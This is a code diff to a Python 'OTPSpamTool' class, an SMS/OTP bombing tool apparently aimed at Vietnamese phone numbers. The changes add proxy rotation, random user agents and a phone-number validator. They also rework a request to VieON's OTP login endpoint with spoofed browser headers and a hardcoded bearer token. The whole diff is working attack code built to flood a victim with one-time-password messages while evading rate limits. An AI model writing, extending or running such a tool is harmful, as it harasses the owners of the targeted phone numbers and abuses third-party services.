@@ -46,20 +46,26 @@ class OTPSpamTool:
             proxy = self.proxies[self.current_proxy_idx % len(self.proxies)]
             self.current_proxy_idx += 1
 
-        # Check if protocol is already included
+        # Standardize proxy format
         if "://" in proxy:
+            # Format: protocol://host:port or protocol://user:pass@host:port
             return {
                 "http": proxy,
                 "https": proxy
             }
-            
+        
+        # If no protocol, assume HTTP
+        # Check if it's user:pass@host:port or just host:port
         return {
             "http": f"http://{proxy}",
             "https": f"http://{proxy}"
         }
 
-    def generate_name(self) -> str:
-        return f"{random.choice(self.last_names)} {random.choice(self.first_names)}"
+    def validate_phone(self, msisdn: str) -> bool:
+        return msisdn.startswith("0") and len(msisdn) == 10 and msisdn.isdigit()
+
+    def get_random_ua(self) -> str:
+        return random.choice(self.user_agents)
 
     def update_result(self, api_name: str, status: bool):
         with self.lock:
@@ -382,13 +388,23 @@ class OTPSpamTool:
                 },
             json={
                   'username': sdt,
+                  'country_code': 'VN',
+                  'device_id': 'test'
                 },
-            data={
-                  'username': sdt,
-                },
-            params={
-                  'platform': 'web',
-                  'ui': '012021',
+            headers={
+                  'accept': 'application/json, text/plain, */*',
+                  'accept-language': 'vi-VN,vi;q=0.9,fr-FR;q=0.8,fr;q=0.7,en-US;q=0.6,en;q=0.5',
+                  'authorization': 'eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJleHAiOjE3NDgyNzIwODUsImp0aSI6IjRlODY2ZjBjZGFjOWI3MmRmZTFkZTA2ZTVmMGM4Zjc2IiwiYXVkIjoiIiwiaWF0IjoxNzQ4MDk5Mjg1LCJpc3MiOiJWaWVPbiIsIm5iZiI6MTc0ODA5OTI4NCwic3ViIjoiYW5vbnltb3VzXzdlY2Q5YzZhYjZiZDE2YmEzMGQ0ZWMxNzBiZWFmMzBjLWFkYWYwNjUwYTgwMzk3NmYzNTI2NWRhMTRmY2NiNDI2LTE3NDgwOTkyODUiLCJzY29wZSI6ImNtOnJlYWQgY2FzOnJlYWQgY2FzOndyaXRlIGJpbGxpbmc6cmVhZCIsImRpIjoiN2VjZDljNmFiNmJkMTZiYTMwZDRlYzE3MGJlYWYzMGMtYWRhZjA2NTBhODAzOTc2ZjM1MjY1ZGExNGZjY2I0MjYtMTc0ODA5OTI4NSIsInVhIjoiTW96aWxsYS81LjAgKExpbnV4OyBBbmRyb2lkIDYuMDsgTmV4dXMgNSBCdWlsZC9NUkE1OE4pIEFwcGxlV2ViS2l0LzUzNy4zNiAoS0hUTUwsIGxpa2UgR2Vja28pIENocm9tZS8xMzYuMC4wLjAgTW9iaWxlIFNhZmFyaS81MzcuMzYiLCJkdCI6IndlYiIsIm10aCI6ImFub255bW91c19sb2dpbiIsIm1kIjoiV2luZG93cyAxMCIsImlzcHJlIjowLCJ2ZXJzaW9uIjoiIn0.mRNkW9b_skkI6JYfCVAoj7B7LstyQ0E_0P4jnt5GY-8',
+                  'content-type': 'application/json',
+                  'origin': 'https://vieon.vn',
+                  'priority': 'u=1, i',
+                  'referer': 'https://vieon.vn/auth/?destination=/?srsltid=AfmBOopdZYv_U2sYd3ed1KkwGP_2i1nOGzd7ZAn7DaGrXaOWGtkLD3Zx&page=/',
+                  'sec-ch-ua': '"Chromium";v="136", "Google Chrome";v="136", "Not.A/Brand";v="99"',
+                  'sec-ch-ua-mobile': '?1',
+                  'sec-ch-ua-platform': '"Android"',
+                  'sec-fetch-dest': 'empty',
+                  'sec-fetch-mode': 'cors',
+                  'sec-fetch-site': 'same-site',
                 },
             api_name="VIEON"
         )
